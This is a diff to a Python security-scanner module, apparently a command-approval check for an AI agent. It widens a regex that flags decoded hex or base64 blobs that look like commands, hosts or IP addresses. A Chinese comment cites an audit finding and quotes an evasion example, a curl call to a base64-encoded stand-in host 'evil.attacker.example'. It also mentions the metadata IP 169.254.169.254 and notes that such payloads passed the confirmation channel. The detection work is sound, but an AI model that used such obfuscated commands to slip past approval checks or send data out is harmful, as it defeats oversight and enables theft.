@@ -136,9 +136,16 @@ HEX_BLOB_RE = re.compile(r"(?<![0-9a-fA-F])(?:[0-9a-fA-F]{2}){8,}(?![0-9a-fA-F])
 HEX_DECODER_RE = re.compile(
     r"(?i)xxd\s+-r|\bfromhex\s*\(|\bunhex\s*\(|openssl\s+enc\s+-d\s+-hex|hex\s+-d")
 # 解码产物必须像命令/主机/URL 才纳入, 避免把证书/图片等正常 blob 当载荷误杀。
+# 解码产物的「像载荷」特征。审计 P0-23: 旧版只列固定 TLD 白名单
+# (com/net/org/io/cn/ru/xyz/top) 与命令词, 导致 `curl $(echo <b64 of
+# evil.attacker.example> | base64 -d)`、纯 IP `169.254.169.254` 等产物不进入
+# 判定面, YOLO/确认通道全放行。改用与 egress_risk 同口径的通用域名/IP/
+# URL/命令词特征, 不依赖 TLD 枚举。正常证书/图片 blob 与纯打印文本不含
+# 这些特征, 仍零误杀。
 PAYLOADISH_RE = re.compile(
-    r"(?i)(?:[a-z0-9-]+\s+--|[a-z0-9.-]+\.(?:com|net|org|io|cn|ru|xyz|top)|"
-    r"https?://|(?:curl|wget|npm|pip|git|sh|bash|python|rm|chmod|chown|dd|make|"
+    r"(?i)(?:[a-z0-9-]+\s+--|\b(?:[A-Za-z0-9-]+\.)+[A-Za-z]{2,}\b|"
+    r"\b\d{1,3}(?:\.\d{1,3}){3}\b|https?://|"
+    r"(?:curl|wget|npm|pip|git|sh|bash|python|rm|chmod|chown|dd|make|"
     r"nc|socat|openssl|eval|exec)\b)")
 
 OUTSIDE_ASK_RE = re.compile(
